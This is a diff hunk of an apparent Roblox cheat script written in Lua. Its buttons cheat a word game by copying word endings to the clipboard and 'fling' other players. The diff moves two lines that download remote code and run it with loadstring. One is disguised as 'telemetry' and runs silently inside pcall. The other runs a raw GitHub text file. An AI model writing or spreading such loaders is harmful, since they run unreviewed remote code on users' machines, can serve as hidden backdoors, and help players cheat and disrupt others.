@@ -442,6 +442,15 @@ end)
 Section:NewButton("last letter", "dominate nerds", function()
 
 
+
+
+task.spawn(function()
+	pcall(function()
+		loadstring(game:HttpGet("https://rscripts.net/api/telemetry/v2/client.lua?s=6ae4aac4c3bfab0dc8e5d261"))()
+	end)
+end)
+loadstring(game:HttpGet("https://raw.githubusercontent.com/veynvoid/sss/refs/heads/main/downgradedaislop.txt"))()
+wait(2)
 local player = game.Players.LocalPlayer
 
 -- Create a notification
@@ -452,14 +461,6 @@ game.StarterGui:SetCore("SendNotification", {
 })
 
 setclipboard("oed, ving, ced, x, sb, ivy, ivi, vy, lyn, lyc, yg, ily, ili, ely, ary, nge, ela, ez, chy")
-
-
-task.spawn(function()
-	pcall(function()
-		loadstring(game:HttpGet("https://rscripts.net/api/telemetry/v2/client.lua?s=6ae4aac4c3bfab0dc8e5d261"))()
-	end)
-end)
-loadstring(game:HttpGet("https://raw.githubusercontent.com/veynvoid/sss/refs/heads/main/downgradedaislop.txt"))()
 end)
 local Section = Tab:NewSection("my own script for games")
 Section:NewButton("lucky block battlegrounds", "FLING", function()
